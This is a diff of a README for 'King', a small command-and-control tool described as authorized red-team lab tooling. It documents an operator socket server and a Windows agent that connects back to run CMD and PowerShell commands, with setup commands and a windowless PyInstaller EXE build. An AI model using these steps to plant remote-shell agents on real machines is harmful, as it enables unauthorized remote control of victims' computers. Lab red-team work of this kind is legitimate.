@@ -1,36 +1,50 @@
-# King — Lightweight C2 Remote Shell Agent (Lab Only)
+# King — Lightweight Lab C2 (Authorized Use Only)
 
-Authorized Red Team cybersecurity lab tooling.
+Strictly for authorized Red Team cybersecurity lab testing.
 
 ## Components
 
-| File | Role |
-|------|------|
-| `c2_server.py` | Operator-side socket server |
-| `c2_agent.py` | Windows target agent |
+- `c2_server.py` — Operator console (Python socket server)
+- `c2_agent.py` — Windows agent (CMD / PowerShell only)
 
 ## Features
 
-- CMD access (`cmd <command>`)
-- PowerShell access (`ps <command>`)
-- Shared-secret token handshake (SHA-256)
-- Auto-reconnect on drop
-- Server-side audit logging (`c2_audit.log`)
-- Standalone EXE via PyInstaller
+| Feature | Status |
+|---------|--------|
+| CMD access (`cmd <command>`) | ✅ |
+| PowerShell access (`ps <command>`) | ✅ |
+| Shared-secret token auth | ✅ |
+| Auto-reconnect | ✅ |
+| Server-side audit logging (`c2_audit.log`) | ✅ |
+| Standalone EXE (PyInstaller) | ✅ |
+| Persistence / privilege escalation / AV evasion / data exfil | ❌ intentionally absent |
 
-## Quick start
+## Quick start (lab)
 
-1. Edit `SECRET`, `HOST`/`PORT` in `c2_server.py` and matching values in `c2_agent.py`.
-2. Operator: `python c2_server.py`
-3. Target (Windows): `python c2_agent.py` or build EXE:
-   ```
-   pip install pyinstaller
-   pyinstaller --onefile --noconsole --name c2_agent c2_agent.py
-   ```
-4. At `c2>` prompt:
-   - `cmd whoami`
-   - `ps Get-Process | Select-Object -First 5`
+```bash
+# Terminal 1 — server (any OS with Python 3)
+python c2_server.py --host 0.0.0.0 --port 4444 --token "your-lab-token"
 
-## Scope
+# Terminal 2 — agent on Windows lab host
+python c2_agent.py --host <SERVER_IP> --port 4444 --token "your-lab-token"
+```
 
-Strictly for authorized lab testing. No persistence, no privilege escalation, no AV evasion, no data exfiltration.
+Operator commands:
+
+```
+c2> cmd whoami
+c2> ps Get-Process | Select-Object -First 5
+c2> exit
+```
+
+## Build standalone agent EXE (on Windows)
+
+```bash
+pip install pyinstaller
+pyinstaller --onefile --noconsole --name c2_agent c2_agent.py
+# Output: dist/c2_agent.exe
+```
+
+## Warning
+
+Authorized lab use only. No persistence, no privilege escalation, no AV evasion, no data exfiltration by design.
